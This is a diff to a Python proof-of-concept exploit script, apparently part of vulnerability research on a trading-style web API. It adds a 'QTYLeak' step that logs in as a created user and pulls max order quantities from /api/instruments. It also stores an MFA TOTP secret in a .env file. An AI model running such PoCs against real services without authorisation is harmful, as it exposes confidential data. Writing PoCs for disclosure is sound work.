@@ -78,9 +78,9 @@ def create_test_user(admin_session, tokens):
     totp_r = admin_session.post(f"http://{URL}:8080/api/mfa/setup", json={}, headers={"X-CSRF-Token": f"{tokens[1]}"})
     data   = totp_r.json()
     secret = data["secret"]
-    set_key("GhostWrite/.env", "TOTP", f"True")
+    set_key("QTYLeak/.env", "TOTP", f"True")
     os.environ["TOTP"] = "True"
-    set_key("GhostWrite/.env", "TOTP_CODE", f"{secret}")
+    set_key("QTYLeak/.env", "TOTP_CODE", f"{secret}")
     os.environ["TOTP_CODE"] = secret
     code   = pyotp.TOTP(secret).now() # type: ignore
     admin_session.post(f"http://{URL}:8080/api/mfa/enable", json={"code": f"{code}"}, headers={"X-CSRF-Token": f"{tokens[1]}"})
@@ -101,18 +101,32 @@ def create_test_user(admin_session, tokens):
       create_process.failure("Auditor Role user was not created")
       sys.exit(1)
 
+def QTY_Leak():
+  qty = log.progress("Running QTYLeak Full PoC")
+  qty_session = requests.Session()
+  qty_session.post(f"http://{URL}:8080/api/login", json={"email": "qtyleak@qtyleak.com", "password": f"{ADMIN_PASS}"})
+  qtys= qty_session.get(f"http://{URL}:8080/api/instruments")
+  if qtys.status_code == 200:
+    for info in qtys.json():
+      log.info(f"QTY Info for {info["symbol"]} -> \033[95m{info["max_order_qty"]}\033[0m")
+      log.success("QTYLeak was successfullly executed.")
+  else:
+    qty.failure(f"\033[95mQTYLeak failed -> Status Code: {qtys.status_code}\033[0m")
+
 if __name__ == "__main__":
   try:
     print_banner()
     admin_session, tokens = admin_login()
     create_test_user(admin_session, tokens)
+    QTY_Leak()
   except (KeyError, TypeError):
     log.failure("Previous .env key are present on .env file, the programm will proceed to clean them")
     for k in ("TOTP", "TOTP_CODE"):
-        unset_key("LedgerBleed/.env", k)
+        unset_key("QTYLeak/.env", k)
         os.environ.pop(k, None)
     time.sleep(1)
     SECRETS = load_dotenv()
     time.sleep(1)
     admin_session, tokens = admin_login()
     create_test_user(admin_session, tokens)
+    QTY_Leak()
